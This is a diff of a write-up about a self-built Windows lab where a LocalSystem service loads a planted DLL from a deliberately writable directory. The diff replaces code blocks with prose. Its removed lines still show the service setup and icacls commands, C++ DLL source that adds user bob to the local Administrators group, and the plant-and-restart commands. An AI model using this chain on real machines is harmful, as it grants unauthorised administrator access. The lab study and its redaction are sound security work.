@@ -79,20 +79,14 @@ stealth.
 
 ### Building the vulnerable service
 
-The service is mine. I wrote it, compiled it and installed it, specifically so
-there would be something to hijack:
+The service is mine. I wrote a small C++ service that probes for a plugin DLL
+on startup, compiled it with MinGW, installed it into `C:\Program
+Files\EuroSky\bin\` and registered it to start automatically under the
+`LocalSystem` account.
 
-```
-x86_64-w64-mingw32-g++ EuroSky_InventorySync.cpp -o EuroSky_InventorySync.exe \
-    -static-libgcc -static-libstdc++
-
-sc create EuroSky_InventorySync \
-    binPath= "C:\Program Files\EuroSky\bin\EuroSky_InventorySync.exe" \
-    start= auto obj= LocalSystem
-```
-
-`obj= LocalSystem` is what makes this interesting. Anything the service loads
-runs with the machine's highest local authority.
+That last part is what makes the rest interesting. A service running as
+`LocalSystem` executes anything it loads with the machine's highest local
+authority, so the question becomes which file it loads.
 
 ### Finding the phantom with Procmon
 
@@ -116,16 +110,11 @@ for a file that is absent, in a directory you might be able to write to.
 
 ### The permission that made it work
 
-This is the part that needs saying plainly: **the directory was writable
-because I made it writable.** While building the lab I ran:
-
-```
-icacls "C:\Program Files\EuroSky\bin" /grant bob:(OI)(CI)M
-```
-
-That grants `bob` modify rights on the service directory and everything under
-it. It is a misconfiguration I introduced on purpose so that the rest of the
-chain had somewhere to start.
+This needs saying directly: **the directory was writable because I made it
+writable.** While building the lab I granted the `bob` account modify rights on
+the service directory and everything under it, with `icacls`. It is a
+misconfiguration I introduced on purpose so that the rest of the chain had
+somewhere to start.
 
 That shortcut costs the result something. Finding a service with a phantom
 dependency is common, but finding one whose directory a standard user can write
@@ -134,50 +123,27 @@ this post demonstrates the mechanism rather than how often it is available.
 
 ### The payload
 
-The DLL exports the function the service asks for and does one thing:
-
-```cpp
-void FileSync() {
-    LOCALGROUP_MEMBERS_INFO_3 memberInfo = { 0 };
-    memberInfo.lgrmi3_domainandname = (LPWSTR)L"bob";
-
-    NET_API_STATUS status = NetLocalGroupAddMembers(
-        NULL,               // local machine
-        L"Administrators",  // target group
-        3,                  // level 3: name-based
-        (LPBYTE)&memberInfo,
-        1);
-}
-
-extern "C" __declspec(dllexport) void StartSync() {
-    FileSync();
-}
-```
-
-Compiled against `netapi32`:
-
-```
-x86_64-w64-mingw32-g++ -shared -o inventory_helper_ext.dll \
-    inventory_helper_ext.cpp -lnetapi32
-```
+The DLL has to satisfy two requirements and nothing else. It must export a
+function with the name the service looks up, and that function must do its work
+outside `DllMain` for the loader-lock reason above. Inside the exported
+function, a single call to `NetLocalGroupAddMembers` with information level 3
+adds `bob` to the local `Administrators` group.
 
 `NetLocalGroupAddMembers` is a documented, supported Windows API rather than a
 trick: it is the same call the Computer Management console makes when an
 administrator adds someone to a group. Its only attraction here is convenience,
 since it avoids touching the SAM hive directly and avoids reimplementing
-anything.
+anything. As the findings below explain, that convenience costs more in
+visibility than it saves in effort.
+
+I am describing the shape of the DLL rather than publishing it. The mechanism
+is the interesting part, and it is fully specified by the two requirements
+above.
 
 ### Running it
 
-Drop the DLL into the writable directory, restart the service, check the group:
-
-```
-copy inventory_helper_ext.dll "C:\Program Files\EuroSky\bin\"
-net stop EuroSky_InventorySync && net start EuroSky_InventorySync
-net localgroup Administrators
-```
-
-`bob` is in the list.
+The DLL goes into the writable directory, the service is restarted, and the
+local Administrators group picks up a new member.
 
 ## Output
 
